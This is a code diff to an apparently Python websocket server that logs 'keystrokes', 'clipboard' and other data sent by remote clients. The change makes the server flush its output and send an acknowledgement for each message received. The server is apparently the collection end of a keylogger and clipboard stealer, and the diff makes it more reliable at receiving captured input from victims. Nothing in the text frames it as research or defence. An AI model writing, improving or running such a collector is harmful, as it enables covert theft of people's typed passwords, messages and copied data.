@@ -23,11 +23,14 @@ async def handle_client(websocket, path=None):
                 content = data.get("data", "")
                 
                 if msg_type == "keystrokes":
-                    print(f"[{timestamp}] [KEYS] {client_address}: {content}")
+                    print(f"[{timestamp}] [KEYS] {client_address}: {content}", flush=True)
+                    await websocket.send(json.dumps({"status": "ACK", "type": "keystrokes"}))
                 elif msg_type == "clipboard":
-                    print(f"[{timestamp}] [CLIP] {client_address}: {content}")
+                    print(f"[{timestamp}] [CLIP] {client_address}: {content}", flush=True)
+                    await websocket.send(json.dumps({"status": "ACK", "type": "clipboard"}))
                 else:
-                    print(f"[{timestamp}] [DATA] {client_address}: {content}")
+                    print(f"[{timestamp}] [DATA] {client_address}: {content}", flush=True)
+                    await websocket.send(json.dumps({"status": "ACK", "type": "data"}))
                     
             except json.JSONDecodeError:
                 print(f"[-] Received non-JSON message from {client_address}: {message}")
